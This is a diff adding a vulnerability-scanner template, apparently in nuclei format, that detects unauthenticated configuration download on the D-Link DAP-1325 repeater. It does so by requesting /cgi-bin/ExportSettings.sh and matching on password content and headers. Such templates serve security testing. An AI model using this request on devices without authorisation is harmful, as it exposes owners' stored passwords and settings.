@@ -1,0 +1,39 @@
+id: dlink-config-dump
+name: D-Link DAP-1325 - Information Disclosure
+author: gy741
+severity: critical
+description: Security vulnerability known as Unauthenticated access to settings or Unauthenticated configuration download. This vulnerability occurs when a device, such as a repeater, allows the download of user settings without requiring proper authentication.
+tags:
+- misconfig
+- config
+- dump
+- dlink
+- auth-bypass
+- disclosure
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/51556
+- https://www.dropbox.com/s/eqz0ntlzqp5472l/DAP-1325.mp4?dl=0
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /cgi-bin/ExportSettings.sh
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - Password
+    case-insensitive: true
+  - type: regex
+    condition: and
+    part: header
+    regex:
+    - (?i-ms:filename="(.*)_Settings.dat)
+    - (?i-ms:application/octet-stream)
+  - type: status
+    status:
+    - 200
